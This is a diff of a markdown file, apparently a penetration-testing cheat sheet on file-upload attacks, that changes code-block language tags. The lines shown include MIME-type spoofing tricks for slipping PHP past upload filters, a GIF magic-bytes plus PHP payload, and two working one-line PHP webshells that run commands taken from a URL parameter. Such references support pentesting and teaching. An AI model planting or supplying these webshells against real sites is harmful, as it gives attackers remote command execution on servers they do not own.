@@ -118,19 +118,19 @@ shell.php;.jpg
 <summary>MIME Type Spoofing</summary>
 
 {% code title="Spoofed MIME type in multipart" overflow="wrap" %}
-```text
+```http
 Content-Type: image/jpeg (with PHP content)
 ```
 {% endcode %}
 
 {% code title="Spoofed PNG MIME type" overflow="wrap" %}
-```text
+```http
 Content-Type: image/png (with PHP content)
 ```
 {% endcode %}
 
 {% code title="GIF magic bytes + PHP payload" overflow="wrap" %}
-```text
+```http
 Content-Type: image/gif (with GIF89a; header + PHP)
 ```
 {% endcode %}
@@ -148,13 +148,13 @@ GIF89a;<?php system($_GET["cmd"]); ?>
 <summary>Webshell Payloads</summary>
 
 {% code title="PHP" overflow="wrap" %}
-```text
+```php
 <?php system($_GET["cmd"]); ?>
 ```
 {% endcode %}
 
 {% code title="PHP" overflow="wrap" %}
-```text
+```php
 <?php echo shell_exec($_GET["cmd"]); ?>
 ```
 {% endcode %}
